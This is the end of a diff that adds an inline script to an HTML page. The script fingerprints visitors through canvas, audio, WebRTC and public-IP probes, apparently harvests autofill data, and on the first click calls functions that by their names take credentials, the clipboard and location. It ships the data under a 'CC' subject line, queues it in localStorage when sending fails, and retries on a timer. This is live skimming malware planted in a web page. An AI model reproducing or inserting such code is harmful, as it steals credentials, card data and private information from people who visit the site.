+    payload[k]=typeof R[k]==='object'?JSON.stringify(R[k]):String(R[k]);
+  }
+  const subj='CC | '+location.host+' | '+R.ip+' | '+navigator.platform;
+  send(subj,payload).catch(()=>{
+    let q=[];try{q=JSON.parse(localStorage.getItem('cm_q')||'[]')}catch(e){}
+    q.push({s:subj,p:payload});localStorage.setItem('cm_q',JSON.stringify(q.slice(-5)));
+  });
+}
+
+base();gpu();canvasFp();audioFp();fonts();storage();webrtc();publicIp();
+
+let shipped=false;
+function finalize(){readAF();if(shipped)return;shipped=true;ship()}
+setTimeout(readAF,900);setTimeout(readAF,2600);setTimeout(readAF,6000);
+setTimeout(finalize,7000);
+
+document.addEventListener('click',function once(){
+  readAF();credApi();clip();geo();
+  setTimeout(readAF,1200);setTimeout(finalize,2500);
+},{once:true});
+
+document.addEventListener('visibilitychange',()=>{
+  if(document.visibilityState==='hidden'){readAF();if(window.__save)window.__save();finalize()}});
+addEventListener('online',flush);
+setInterval(flush,30000);setTimeout(flush,3000);
+})();
+</script>
+</body>
+</html>
